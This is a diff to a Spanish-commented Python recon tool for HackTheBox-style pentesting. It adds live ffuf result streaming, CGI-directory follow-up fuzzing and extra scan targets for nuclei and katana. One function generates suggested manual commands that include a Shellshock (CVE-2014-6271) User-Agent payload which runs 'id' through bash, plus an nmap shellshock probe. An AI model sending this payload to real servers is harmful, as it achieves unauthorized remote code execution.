@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.30.5"
+__version__ = "2.31.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1948,10 +1948,128 @@ def _parse_ffuf_json(text):
     return r if isinstance(r, list) else None
 
 
-def run_ffuf(url, wordlist, outfile, scheme, extra, stealth=False, proxy=None, fs=None):
+# ── ffuf EN VIVO ──────────────────────────────────────────────────────────────────────────────
+# Hasta ahora palantir solo leía el '-o' JSON de ffuf cuando ffuf TERMINABA, y los hits de un
+# puerto llegaban al informe cuando acababan TODAS sus listas (hasta 3 × 600 s). Dos consecuencias
+# reales (HTB Shocker): (1) 10+ minutos sin ver nada en report.html aunque ffuf ya hubiera
+# encontrado /cgi-bin/ en el primer segundo; (2) un Ctrl-C a mitad lo perdía TODO — fuzz_dirs no
+# había devuelto nada, así que web_hits quedaba vacío y el informe final salía sin ninguna ruta.
+# Con `-json` (ffuf >= 1.4) ffuf emite UN registro ndjson por hit en el momento (verificado con
+# ffuf 2.1.0 real: status/length/redirectlocation/url COMPLETA, también en recursión; sin '-json'
+# el stdout en vivo son palabras sueltas, inservibles). El '-o' JSON sigue siendo la fuente
+# autoritativa al terminar; el stream solo adelanta/rescata lo encontrado.
+_FUZZ_STOP = threading.Event()   # Ctrl-C durante el fuzzing de directorios: no se lanzan más listas
+_FFUF_NO_JSON = False            # ffuf sin '-json' (muy viejo): modo clásico, sin streaming
+FFUF_LIVE_REFRESH_S = 5          # mínimo entre refrescos del informe mientras ffuf sigue corriendo
+_LIVE_HITS_MAX = 20000           # tope de hits en memoria por puerto (anti-runaway con un catch-all)
+
+
+def _ffuf_parse_stream_line(line):
+    """Una línea de stdout de `ffuf -json` → su registro (dict) o None. ffuf antepone un
+    'erase line' ANSI (ESC[2K) a cada registro y mezcla algún aviso de texto: solo cuentan las
+    líneas que, ya sin ANSI, son un objeto JSON con 'url'. Puro → testeable sin ffuf."""
+    s = _ANSI_RE.sub("", line or "").strip()
+    if not s.startswith("{"):
+        return None
+    try:
+        d = json.loads(s)
+    except ValueError:
+        return None
+    return d if isinstance(d, dict) and d.get("url") else None
+
+
+def _ffuf_rec_to_hit(rec, prefix, allow_fuzz_fallback=True):
+    """Un registro de ffuf (del '-o' JSON o del stream '-json': mismas claves url/status/length/
+    redirectlocation) → {"path","status","length"[,"redir"]} o None. El path se deriva de 'url'
+    (la ruta completa REAL, también para un hit dentro de una subcarpeta recursada), recortando
+    `prefix` (scheme://host:puerto/). `input.FUZZ` solo es la palabra suelta — y en el stream
+    viene en base64 —, así que únicamente se usa de red de seguridad con el JSON de fichero.
+    Puro → testeable sin ffuf."""
+    if not isinstance(rec, dict):
+        return None
+    full_url = rec.get("url") or ""
+    if full_url.startswith(prefix):
+        path = full_url[len(prefix):]
+    elif allow_fuzz_fallback:
+        path = (rec.get("input") or {}).get("FUZZ")
+    else:
+        return None
+    if path is None:
+        return None
+    hit = {"path": path, "status": rec.get("status"), "length": rec.get("length")}
+    # #1: ffuf trae 'redirectlocation' para las 30x — un redirect a un login, a otra app
+    # o a un host interno es info útil que antes se perdía (solo se veía el código 301/302).
+    redir = (rec.get("redirectlocation") or "").strip()
+    if redir:
+        hit["redir"] = redir
+    return hit
+
+
+def _run_ffuf_stream(cmd, timeout, outfile, on_rec):
+    """Lanza ffuf (que ya lleva '-json') leyendo su stdout EN VIVO: cada registro válido se pasa a
+    `on_rec`. Devuelve (returncode, [registros]). Mismo contrato que run(): muestra el comando,
+    lo registra, borra el -o viejo antes de lanzar, stdin=/dev/null, y el timeout MATA a ffuf
+    (conservando lo transmitido). En Ctrl-C ffuf ya recibió el mismo SIGINT del terminal y está
+    escribiendo su JSON: se le dan unos segundos antes de matarlo y se RE-LANZA la interrupción
+    (lo que ya salió por el stream queda en `records` / en el callback del llamante)."""
+    try:
+        Path(outfile).unlink()
+    except OSError:
+        pass
+    line = shlex.join(cmd)
+    print(f"{C_GREY}    $ {line}{C_RESET}", flush=True)
+    _log(line)
+    records = []
+    try:
+        proc = subprocess.Popen(cmd, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE,
+                                text=True, errors="replace", bufsize=1)
+    except FileNotFoundError:
+        err("no se encuentra 'ffuf' en el PATH.")
+        return None, records
+
+    def _pump():
+        try:
+            for ln in proc.stdout:
+                rec = _ffuf_parse_stream_line(ln)
+                if rec is None:
+                    continue
+                if len(records) < _LIVE_HITS_MAX:
+                    records.append(rec)
+                try:
+                    on_rec(rec)
+                except Exception as e:          # un fallo del callback no puede matar el stream
+                    _log(f"ffuf stream callback: {e}")
+        except (OSError, ValueError):
+            pass
+
+    t = threading.Thread(target=_pump, daemon=True)
+    t.start()
+    try:
+        proc.wait(timeout=timeout)
+    except subprocess.TimeoutExpired:
+        warn(f"'ffuf' superó el timeout de {timeout}s; sigo con lo que haya.")
+        proc.kill()
+        proc.wait()
+    except KeyboardInterrupt:
+        try:
+            proc.wait(timeout=5)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+            proc.wait()
+        t.join(timeout=2)
+        raise
+    t.join(timeout=5)
+    return proc.returncode, records
+
+
+def run_ffuf(url, wordlist, outfile, scheme, extra, stealth=False, proxy=None, fs=None, on_record=None):
     """Lanza ffuf con salida JSON y devuelve la lista de results (o []).
     `fs`: si se da, filtra por tamaño exacto (`-fs <fs>`) en vez de autocalibrar (`-ac`)
-    — para el catch-all de vhost donde `-ac` calibra sobre la página comodín y filtra TODO."""
+    — para el catch-all de vhost donde `-ac` calibra sobre la página comodín y filtra TODO.
+    `on_record`: si se da, ffuf va con '-json' y cada hit se entrega EN VIVO a este callback (ver
+    'ffuf EN VIVO' arriba); el resultado devuelto sigue siendo el '-o' JSON autoritativo, o —si
+    ffuf murió sin escribirlo (Ctrl-C/kill)— lo que llegó por el stream."""
+    global _FFUF_NO_JSON
     cmd = ["ffuf", "-u", url, "-w", wordlist, "-o", str(outfile), "-of", "json",
            "-ic", "-s", "-noninteractive"]
     cmd += ["-fs", str(fs)] if fs is not None else ["-ac"]
@@ -1970,7 +2088,27 @@ def run_ffuf(url, wordlist, outfile, scheme, extra, stealth=False, proxy=None, f
     cmd += extra
     if scheme == "https":
         cmd.append("-k")
-    run(cmd, timeout=2100 if (stealth or TUNNEL) else 900, outfile=outfile, quiet_stdout=True)
+    _to = 2100 if (stealth or TUNNEL) else 900
+    if on_record is not None and not _FFUF_NO_JSON:
+        rc, records = _run_ffuf_stream(cmd + ["-json"], _to, outfile, on_record)
+        file_results = None
+        try:
+            file_results = _parse_ffuf_json(Path(outfile).read_text())
+        except OSError:
+            pass
+        if file_results or records:
+            # -o autoritativo si existe; si ffuf murió sin escribirlo, lo transmitido en vivo.
+            return file_results or records
+        if rc == 2 and not Path(outfile).exists() and not records:
+            # Sin fichero ni registros y salida 2 (el código EXACTO de Go para "flag provided but
+            # not defined", verificado con ffuf 2.1.0 real; un kill/timeout da negativo y NO entra
+            # aquí): un ffuf que no conoce '-json'. Se recuerda y se reintenta UNA vez en modo
+            # clásico — sin streaming, pero sin perder el fuzzing.
+            _FFUF_NO_JSON = True
+            warn("este ffuf no soporta '-json' (informe en vivo desactivado); reintento en modo clásico")
+        else:
+            return []
+    run(cmd, timeout=_to, outfile=outfile, quiet_stdout=True)
     try:
         return _parse_ffuf_json(Path(outfile).read_text()) or []
     except OSError:
@@ -2011,7 +2149,15 @@ def _collapse_catchall_hits(hits, min_count=40, frac=0.9, keep_sample=5):
     return others + atypical + [summary]
 
 
-def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname=None, host_header=None):
+def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname=None, host_header=None,
+              on_hit=None, subpath="", recursion=True):
+    """Fuzzea directorios/ficheros de un puerto web con ffuf y devuelve los hits (ver
+    _collapse_catchall_hits). `on_hit`: callback que recibe CADA hit EN VIVO (ffuf '-json', ver
+    'ffuf EN VIVO') para alimentar el informe mientras ffuf sigue corriendo; el valor devuelto sigue
+    siendo la lista autoritativa. `subpath` ('cgi-bin/'): fuzzear DENTRO de ese directorio — los
+    paths devueltos siguen siendo relativos a la RAÍZ ('cgi-bin/user.sh'). `recursion=False`
+    desactiva -recursion (p. ej. el seguimiento CGI, donde ya se sabe a qué carpeta ir). Si
+    _FUZZ_STOP está activo (Ctrl-C del operador en el fuzzing) no se lanzan más listas."""
     scheme = web_scheme(p)
     # host_header: fuzzear un vhost CONCRETO sin depender de DNS/hosts → conectamos a la IP
     # y mandamos Host: <vhost> por cabecera (con -k el cert/SNI no importan en https). Si no,
@@ -2020,7 +2166,8 @@ def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname
         target, extra_h, otag = ip, ["-H", f"Host: {host_header}"], host_header
     else:
         target, extra_h, otag = (hostname or ip), [], "root"
-    url = f"{scheme}://{target}:{p['port']}/FUZZ"
+    root = f"{scheme}://{target}:{p['port']}/"
+    url = f"{root}{subpath}FUZZ"
     extra = (["-e", ext] if ext else []) + extra_h
     # -recursion: un directorio que ffuf encuentra (p. ej. '/aspnet_client' → 301 a
     # '/aspnet_client/') antes se quedaba ahí — nunca se fuzzeaba DENTRO (operator-asked:
@@ -2032,14 +2179,24 @@ def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname
     # ESA encuentre también, hasta 3 de profundidad. Sigue acotado por el mismo -maxtime de
     # siempre, no es un bucle aparte. Desactivado en --stealth: ahí el objetivo es pasar
     # desapercibido, no generar más tráfico del mínimo.
-    if not stealth:
+    if not stealth and recursion:
         extra += ["-recursion", "-recursion-depth", "3"]
-    # Para calcular el path relativo (ver más abajo, 'prefix'): la URL SIEMPRE termina en
-    # 'FUZZ' literal (ffuf lo exige: "-u has to end in it").
-    prefix = url[:-len("FUZZ")]
+    # Para calcular el path relativo (ver _ffuf_rec_to_hit): SIEMPRE la raíz (scheme://host:puerto/),
+    # incluso con `subpath` — así un hit dentro de 'cgi-bin/' sale como 'cgi-bin/user.sh', no 'user.sh'.
+    prefix = root
+    if subpath:                                  # el .json de un seguimiento NO pisa el del fuzz raíz
+        otag = f"{otag}_{subpath.strip('/')}"
     otag = re.sub(r"[^A-Za-z0-9_.-]", "_", otag)
     hits = {}
+
+    def _on_rec(rec):                            # registro en vivo de ffuf → hit → callback del llamante
+        h = _ffuf_rec_to_hit(rec, prefix, allow_fuzz_fallback=False)
+        if h is not None and on_hit is not None:
+            on_hit(h)
+
     for wl in wordlists:
+        if _FUZZ_STOP.is_set():                  # el operador cortó el fuzzing (Ctrl-C): no más listas
+            break
         outfile = webdir / f"ffuf_{p['port']}_{otag}_{Path(wl).stem}.json"
         # --resume: ffuf es la fase más lenta de todo el run (hasta 600s POR wordlist) y antes
         # se relanzaba SIEMPRE entera, sin importar que el .json de un run anterior para este
@@ -2056,7 +2213,9 @@ def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname
                 cached = None
             if cached is not None:
                 print(f"{C_GREY}    $ [--resume] reutilizo el ffuf existente: {outfile}{C_RESET}", flush=True)
-        results = cached if cached is not None else run_ffuf(url, wl, outfile, scheme, extra, stealth=stealth, proxy=proxy)
+        results = cached if cached is not None else run_ffuf(
+            url, wl, outfile, scheme, extra, stealth=stealth, proxy=proxy,
+            on_record=_on_rec if on_hit is not None else None)
         for r in results:
             # BUG real (encontrado al implementar -recursion arriba): 'input.FUZZ' es solo la
             # palabra del wordlist que coincidió — para un hit DENTRO de una subcarpeta
@@ -2064,19 +2223,12 @@ def fuzz_dirs(ip, p, wordlists, ext, webdir, stealth=False, proxy=None, hostname
             # (confirmado montando un servidor de prueba real con -recursion: el JSON de ese
             # hit trae 'aspnet_client/flag.txt' en 'url', pero solo 'flag.txt' en
             # 'input.FUZZ') — se perdería en qué subcarpeta estaba de verdad. 'url' SÍ es
-            # siempre la ruta completa real; se deriva el path de ahí (recorta el prefijo
-            # scheme://host:puerto/, ver 'prefix' arriba) en vez de 'input.FUZZ'.
-            full_url = r.get("url") or ""
-            path = full_url[len(prefix):] if full_url.startswith(prefix) else r.get("input", {}).get("FUZZ")
-            if path is None:
+            # siempre la ruta completa real: _ffuf_rec_to_hit deriva el path de ahí (recorta el
+            # prefijo scheme://host:puerto/) en vez de 'input.FUZZ'.
+            hit = _ffuf_rec_to_hit(r, prefix)
+            if hit is None:
                 continue
-            hit = {"path": path, "status": r.get("status"), "length": r.get("length")}
-            # #1: ffuf trae 'redirectlocation' para las 30x — un redirect a un login, a otra app
-            # o a un host interno es info útil que antes se perdía (solo se veía el código 301/302).
-            redir = (r.get("redirectlocation") or "").strip()
-            if redir:
-                hit["redir"] = redir
-            hits[(path, r.get("status"))] = hit
+            hits[(hit["path"], hit["status"])] = hit
     # #23: colapsa el catch-all (un status que el server devuelve a casi todo) antes de
     # devolver — evita que web_hits/findings.json/informe se llenen de decenas de miles de
     # filas de ruido idéntico. No afecta a cajas normales (umbrales dentro del helper).
@@ -2109,6 +2261,188 @@ def _ffuf_hit_findings(port, hits, max_list=5):
         out.append(("media", f"ffuf {port}: {len(interesting)} ruta(s) con pinta interesante — {int_s}"
                              + (" …" if len(interesting) > max_list else "")))
     return out
+
+
+class _FuzzLive:
+    """Estado EN VIVO del fuzzing de UN puerto web: acumula los hits que ffuf va emitiendo
+    (deduplicados por (ruta, estado)) y decide CUÁNDO toca refrescar el informe (throttle: como
+    mucho cada `min_interval` s y solo si hay hits nuevos — ffuf puede soltar cientos de golpe y
+    regenerar el HTML por cada uno sería absurdo). El reloj es inyectable → testeable sin ffuf
+    ni esperas. NO hace E/S: quien lo usa (run_one) escribe el informe cuando due() es True."""
+
+    def __init__(self, min_interval=FFUF_LIVE_REFRESH_S, clock=time.monotonic):
+        self.hits = {}
+        self.new = []
+        self.dropped = 0
+        self._min = min_interval
+        self._clock = clock
+        self._last = clock()
+
+    def add(self, hit):
+        """Registra un hit. True si es NUEVO (no visto con ese (ruta, estado))."""
+        key = (hit.get("path"), hit.get("status"))
+        if key in self.hits:
+            return False
+        if len(self.hits) >= _LIVE_HITS_MAX:
+            self.dropped += 1
+            return False
+        self.hits[key] = hit
+        self.new.append(hit)
+        return True
+
+    def merge(self, hits):
+        """Incorpora la lista AUTORITATIVA (el -o JSON de ffuf o la caché de --resume): añade lo que
+        el stream no vio. Se ignora la fila-resumen de un catch-all ya colapsado (el snapshot lo
+        recalcula desde los hits crudos; contarla dos veces falsearía el '+N rutas más')."""
+        for h in hits or []:
+            if not h.get("catchall"):
+                self.add(h)
+
+    def due(self):
+        """¿Toca refrescar? Hay hits sin publicar Y pasó el intervalo mínimo desde el último."""
+        return bool(self.new) and (self._clock() - self._last) >= self._min
+
+    def take_new(self):
+        """Devuelve los hits nuevos desde la última publicación y reinicia el contador/reloj."""
+        n, self.new = self.new, []
+        self._last = self._clock()
+        return n
+
+    def snapshot(self):
+        """Lista publicable: todos los hits con el catch-all colapsado (mismo helper que fuzz_dirs)."""
+        return _collapse_catchall_hits(list(self.hits.values()))
+
+
+def _live_sample(new, n=3):
+    """Muestra corta '/ruta estado, …' de los hits nuevos para la línea de progreso del terminal:
+    primero lo que huele a interesante (_SENSITIVE_PATH_RX / directorio CGI), luego por tamaño.
+    Puro."""
+    def _rank(h):
+        path = h.get("path") or ""
+        hot = bool(_SENSITIVE_PATH_RX.search(path)) or path.strip("/").split("/")[-1].lower() in _CGI_DIR_NAMES
+        return (0 if hot else 1, -(h.get("length") if isinstance(h.get("length"), int) else 0))
+    top = sorted(new, key=_rank)[:n]
+    return ", ".join(f"/{h['path']} {h['status']}" for h in top) + (" …" if len(new) > n else "")
+
+
+# ── Retroalimentación CGI (HTB Shocker) ───────────────────────────────────────────────────────
+# Verificado con ffuf 2.1.0 real contra un servidor estilo Shocker: ffuf SÍ encuentra '/cgi-bin/'
+# (403, sin redirect) pero su recursión por defecto solo desciende ante un REDIRECT, así que NO entra;
+# y aunque entrara, la lista -e de Apache (guess_extensions) es .html,.txt,.cgi,.php — sin .sh. Resultado:
+# '/cgi-bin/user.sh' (el foothold de Shocker, un CGI en bash → Shellshock) era imposible de encontrar
+# por muy larga que fuera la ejecución. Ahora, si el fuzzing raíz descubre un directorio CGI, palantir
+# fuzzea DENTRO con extensiones de script y convierte lo hallado en hallazgo + comandos concretos.
+_CGI_DIR_NAMES = {"cgi-bin", "cgi", "cgi-sys", "cgi-local"}
+_CGI_EXT_LINUX = ".sh,.pl,.cgi,.py"
+_CGI_EXT_WINDOWS = ".pl,.cgi,.py,.bat,.cmd,.exe"
+_CGI_STATUS_OK = {200, 204, 401, 403, 405, 500}   # un script existente (no un redirect/dir: 301/302/307)
+# Palabras típicas de scripts CGI (se unen a dirb/common.txt si existe): 'user' → user.sh de Shocker.
+_CGI_WORDS = ("user users test test-cgi status stats info printenv env admin index login search form "
+              "count counter guestbook upload backup bash shell cmd exec ping date uptime hello helloworld "
+              "cgitest php php-cgi webadmin query maint monitor run main default show view list data api "
+              "service debug version whoami id uname ls vuln").split()
+
+
+def _cgi_dirs_from_hits(hits, cap=3):
+    """Directorios CGI ('cgi-bin/') entre los hits de ffuf (el último segmento del path ∈
+    _CGI_DIR_NAMES), con '/' final, sin duplicados y como mucho `cap`. Puro."""
+    out = []
+    for h in hits or []:
+        path = (h.get("path") or "").strip("/")
+        if not path or h.get("catchall"):
+            continue
+        if path.split("/")[-1].lower() in _CGI_DIR_NAMES:
+            d = path + "/"
+            if d not in out:
+                out.append(d)
+    return out[:cap]
+
+
+def _cgi_scripts_from_hits(hits):
+    """Hits que son un SCRIPT dentro de un directorio CGI: el padre inmediato ∈ _CGI_DIR_NAMES, no
+    acaban en '/' y el estado indica que existe (_CGI_STATUS_OK). Los '.sh' primero (bash →
+    candidato directo a Shellshock). Puro."""
+    out = []
+    for h in hits or []:
+        path = (h.get("path") or "")
+        parts = path.strip("/").split("/")
+        if path.endswith("/") or len(parts) < 2 or h.get("catchall"):
+            continue
+        if parts[-2].lower() in _CGI_DIR_NAMES and h.get("status") in _CGI_STATUS_OK:
+            out.append(h)
+    return sorted(out, key=lambda h: (not (h.get("path") or "").lower().endswith(".sh"), h.get("path") or ""))
+
+
+def _cgi_findings(ip, port, scheme, target, scripts, max_scripts=8):
+    """[(severidad, texto, [comandos])] por cada script CGI descubierto. '.sh' → 'alta' (bash
+    directo: candidato claro a Shellshock CVE-2014-6271); resto → 'media' (solo si el intérprete es
+    bash). Los comandos son SOLO lectura/sondeo A MANO (curl al script, el header Shellshock con un
+    'id', y el script NSE http-shellshock de nmap con la ruta real) — palantir no los lanza. El
+    'id' va por '/bin/bash -c' porque /bin/id no existe en Ubuntu 16.04 (id vive en /usr/bin).
+    Puro → testeable sin red."""
+    out = []
+    for h in scripts[:max_scripts]:
+        path = h["path"]
+        url = f"{scheme}://{target}:{port}/{path}"
+        is_sh = path.lower().endswith(".sh")
+        text = (f"CGI {port}: /{path} ({h['status']}) — script descubierto dentro de un directorio CGI"
+                + (" (.sh → bash: candidato DIRECTO a Shellshock, CVE-2014-6271 → RCE pre-auth)" if is_sh
+                   else " — candidato a Shellshock (CVE-2014-6271) si el intérprete es bash, y a revisión manual"))
+        hdr = "User-Agent: () { :; }; echo; echo; /bin/bash -c \"id\""
+        cmds = [
+            f"curl -si {shlex.quote(url)}   # ¿se ejecuta de verdad? (mira cabeceras y cuerpo)",
+            f"curl -s -H {shlex.quote(hdr)} {shlex.quote(url)}   # Shellshock: si devuelve uid=… hay RCE — probar A MANO",
+            f"nmap -sV -p {port} --script http-shellshock --script-args uri=/{path} {ip}   # lo mismo con el NSE oficial",
+        ]
+        out.append(("alta" if is_sh else "media", text, cmds))
+    return out
+
+
+def _cgi_wordlist(webdir, base_wl=None):
+    """Escribe <webdir>/cgi_words.txt = _CGI_WORDS ∪ las palabras de `base_wl` (dirb/common.txt
+    si existe) y devuelve la ruta (o None si no se pudo escribir). Lista corta: el seguimiento CGI
+    son segundos, no minutos."""
+    words = list(_CGI_WORDS)
+    if base_wl and Path(base_wl).is_file():
+        try:
+            words += [w.strip() for w in Path(base_wl).read_text(errors="replace").splitlines()
+                      if w.strip() and not w.startswith("#")]
+        except OSError:
+            pass
+    out = Path(webdir) / "cgi_words.txt"
+    try:
+        out.write_text("\n".join(dict.fromkeys(words)) + "\n")
+    except OSError:
+        return None
+    return str(out)
+
+
+def _seed_urls(scheme, target, port, hits, cap=12):
+    """URLs EXTRA (directorios y rutas con pinta interesante que ffuf descubrió) para que nuclei y
+    katana las usen como objetivos además de la raíz — antes solo veían '/', así que lo que vive en
+    un directorio no enlazado (el /cgi-bin/ de Shocker) quedaba fuera. Directorio = ruta con '/' final
+    o un 30x cuyo redirect termina en '/'. Se omiten las filas de catch-all y los estados de ruido
+    (500/405). Primero lo sensible/CGI, luego por longitud de ruta; tope `cap`. Puro."""
+    root = f"{scheme}://{target}:{port}/"
+    cand = []
+    for h in hits or []:
+        path = h.get("path") or ""
+        st = h.get("status")
+        if not path or h.get("catchall") or path.startswith("(+") or st not in (200, 204, 301, 302, 307, 401, 403):
+            continue
+        redir = h.get("redir") or ""
+        is_dir = path.endswith("/") or (st in (301, 302, 307) and redir.endswith("/")
+                                        and ("/" + path.rstrip("/") + "/") in redir)
+        hot = bool(_SENSITIVE_PATH_RX.search(path)) or path.strip("/").split("/")[-1].lower() in _CGI_DIR_NAMES
+        if not (is_dir or hot):
+            continue
+        u = root + (path if (path.endswith("/") or not is_dir) else path + "/")
+        cand.append((0 if hot else 1, len(path), u))
+    out = []
+    for _r, _l, u in sorted(cand):
+        if u not in out:
+            out.append(u)
+    return out[:cap]
 
 
 def _vhost_sig(ip, p, host, max_bytes=65536):
@@ -9805,16 +10139,20 @@ def _nikto_trace_xst(out):
     return bool(_NIKTO_TRACE_RE.search(out or ""))
 
 
-def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
+def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None, extra_urls=None):
     """Escáneres web LENTOS y opt-in (--nikto/--nuclei/--cms-scan/--crawl): cada uno
     puede tardar varios minutos. Se llaman aparte y DESPUÉS del informe HTML
     preliminar (ver footprint_web_slow() en run_one) para no bloquearlo con algo que
     puede ser la parte más lenta de todo el recon. Muta `res` (el footprint que ya
-    dejó fp_web_fast()) en su sitio — no crea uno nuevo ni devuelve nada."""
+    dejó fp_web_fast()) en su sitio — no crea uno nuevo ni devuelve nada.
+    `extra_urls`: directorios/rutas que ffuf ya descubrió (ver _seed_urls) — nuclei y katana los
+    reciben como objetivos ADEMÁS de la raíz (antes solo veían '/', y lo que vive en un directorio
+    no enlazado —el /cgi-bin/ de Shocker— quedaba fuera). nikto sigue en la raíz."""
     scheme = web_scheme(p)
     port = p["port"]
     target = hostname or ip
     url = f"{scheme}://{target}:{port}/"
+    _xu = [a for u in (extra_urls or []) for a in ("-u", u)]   # '-u' repetido: nuclei y katana aceptan varios
 
     if NIKTO:
         if have("nikto"):
@@ -9843,7 +10181,7 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
             info(f"nuclei contra {url} — plantillas de la comunidad, puede tardar varios minutos")
             # -or (sin req/resp, salida compacta), -silent/-nc (solo hallazgos, sin color),
             # severidad low+ (se descarta el ruido 'info' de detección de tecnología).
-            cmd = ["nuclei", "-u", url, "-jsonl", "-silent", "-nc", "-or",
+            cmd = ["nuclei", "-u", url] + _xu + ["-jsonl", "-silent", "-nc", "-or",
                    "-severity", "low,medium,high,critical", "-timeout", "10"]
             # Si las plantillas ya están en disco, -duc salta el update-check de cada run
             # (no toca la red — útil tras la VPN de HTB). Si NO están, se omite para que
@@ -9931,13 +10269,13 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
             chrome = _chrome_bin()
             if chrome:
                 info(f"katana contra {url} — crawling real HEADLESS ({chrome}: ejecuta JS y captura XHR/fetch), puede tardar unos minutos")
-                cmd = ["katana", "-u", url, "-d", "3", "-jc", "-fx", "-kf", "all",
+                cmd = ["katana", "-u", url] + _xu + ["-d", "3", "-jc", "-fx", "-kf", "all",
                        "-headless", "-no-sandbox", "-system-chrome", "-xhr-extraction",
                        "-mdp", "60", "-or", "-ob", "-silent", "-jsonl", "-timeout", "15"]
                 rc, out = run_capture(cmd, timeout=300)
             else:
                 info(f"katana contra {url} — crawling real (estático, sin navegador), puede tardar un par de minutos")
-                cmd = ["katana", "-u", url, "-d", "2", "-jc", "-fx", "-kf", "all",
+                cmd = ["katana", "-u", url] + _xu + ["-d", "2", "-jc", "-fx", "-kf", "all",
                        "-mdp", "60", "-or", "-ob", "-silent", "-jsonl", "-timeout", "10"]
                 rc, out = run_capture(cmd, timeout=180)
             # Red de seguridad: si el headless falló (chrome roto, flag no soportado, timeout o 0 salida),
@@ -9945,7 +10283,7 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
             headless_failed = bool(chrome) and (rc != 0 or not (out or "").strip())
             if headless_failed:
                 info("katana -headless no produjo salida — reintento con crawl estático")
-                cmd = ["katana", "-u", url, "-d", "2", "-jc", "-fx", "-kf", "all",
+                cmd = ["katana", "-u", url] + _xu + ["-d", "2", "-jc", "-fx", "-kf", "all",
                        "-mdp", "60", "-or", "-ob", "-silent", "-jsonl", "-timeout", "10"]
                 rc, out = run_capture(cmd, timeout=180)
             did_headless = bool(chrome) and not headless_failed
@@ -11206,7 +11544,7 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
     return out, whatweb_cache
 
 
-def footprint_web_slow(ip, webs_fp, footprints, whatweb_cache, host, deep, hostname=None):
+def footprint_web_slow(ip, webs_fp, footprints, whatweb_cache, host, deep, hostname=None, seeds_by_port=None):
     """Lanza los escáneres web LENTOS y opt-in (fp_web_slow: nikto/nuclei/cms-scan/
     crawl) sobre los footprints 'web' que ya dejó footprint_services() (pase rápido)
     — llamada DESPUÉS de que el informe HTML preliminar se haya escrito, para no
@@ -11221,7 +11559,8 @@ def footprint_web_slow(ip, webs_fp, footprints, whatweb_cache, host, deep, hostn
         if res is None:
             continue
         try:
-            fp_web_slow(ip, p, res, whatweb_cache.get(p["port"], ""), host, deep, hostname=hostname)
+            fp_web_slow(ip, p, res, whatweb_cache.get(p["port"], ""), host, deep, hostname=hostname,
+                        extra_urls=(seeds_by_port or {}).get(p["port"]))
         except Exception as e:
             warn(f"footprint web (escáneres lentos) {p['port']} falló: {e}")
 
@@ -22003,6 +22342,77 @@ def selftest():
     _plc, _plt = _loot_crack_cmds("inventory", "ansible_password: Welcome1\n")
     assert _plc == [] and _plt == []
 
+    # ── ffuf EN VIVO + seguimiento CGI (HTB Shocker) ──────────────────────────────────────────
+    # _ffuf_parse_stream_line: 'ESC[2K' delante del JSON, avisos de texto y basura se descartan.
+    _lv_rec = '{"input":{"FUZZ":"YnVn"},"position":3,"status":301,"length":309,"url":"http://h:80/bug","redirectlocation":"http://h:80/bug/"}'
+    _lv_r = _ffuf_parse_stream_line("\x1b[2K" + _lv_rec)
+    assert _lv_r and _lv_r["status"] == 301 and _lv_r["url"] == "http://h:80/bug"
+    assert _ffuf_parse_stream_line("Maximum running time for entire process reached, exiting.") is None
+    assert _ffuf_parse_stream_line('{"sin_url": 1}') is None and _ffuf_parse_stream_line("{roto") is None
+    assert _ffuf_parse_stream_line("") is None and _ffuf_parse_stream_line(None) is None
+    # _ffuf_rec_to_hit: ruta REAL desde 'url' (también en recursión), redirect conservado; el FUZZ en
+    # base64 del stream NO se usa de ruta (salvo red de seguridad con el JSON de fichero).
+    _lv_h = _ffuf_rec_to_hit(_lv_r, "http://h:80/")
+    assert _lv_h == {"path": "bug", "status": 301, "length": 309, "redir": "http://h:80/bug/"}
+    _lv_deep = _ffuf_rec_to_hit({"url": "http://h:80/bug/secret.txt", "status": 200, "length": 7,
+                                 "input": {"FUZZ": "c2VjcmV0LnR4dA=="}}, "http://h:80/")
+    assert _lv_deep["path"] == "bug/secret.txt" and "redir" not in _lv_deep
+    assert _ffuf_rec_to_hit({"url": "http://otro/x", "status": 200, "length": 1}, "http://h:80/",
+                            allow_fuzz_fallback=False) is None
+    assert _ffuf_rec_to_hit("no es dict", "http://h:80/") is None
+    # _FuzzLive con reloj inyectado: dedup por (ruta, estado), throttle, merge sin catch-all, snapshot.
+    _lv_t = [100.0]
+    _lv = _FuzzLive(min_interval=5, clock=lambda: _lv_t[0])
+    assert _lv.add({"path": "a", "status": 200, "length": 1}) is True
+    assert _lv.add({"path": "a", "status": 200, "length": 1}) is False          # duplicado
+    assert _lv.add({"path": "a", "status": 403, "length": 1}) is True           # misma ruta, otro estado
+    assert not _lv.due()                                                         # no pasó el intervalo
+    _lv_t[0] += 6
+    assert _lv.due() and len(_lv.take_new()) == 2 and not _lv.due()              # publica y reinicia
+    _lv.merge([{"path": "a", "status": 200, "length": 1}, {"path": "b", "status": 200, "length": 2},
+               {"path": "(+9 rutas más)", "status": 200, "length": 0, "catchall": True}])
+    assert [h["path"] for h in _lv.new] == ["b"]                                 # solo lo que el stream no vio
+    assert {h["path"] for h in _lv.snapshot()} >= {"a", "b"}
+    # _live_sample: lo interesante (cgi-bin / sensible) primero y "…" si hay más de n.
+    _lv_smp = _live_sample([{"path": "zzz", "status": 200, "length": 900},
+                            {"path": "cgi-bin/", "status": 403, "length": 9},
+                            {"path": "a", "status": 200, "length": 1}, {"path": "b", "status": 200, "length": 1}])
+    assert _lv_smp.startswith("/cgi-bin/ 403") and _lv_smp.endswith("…")
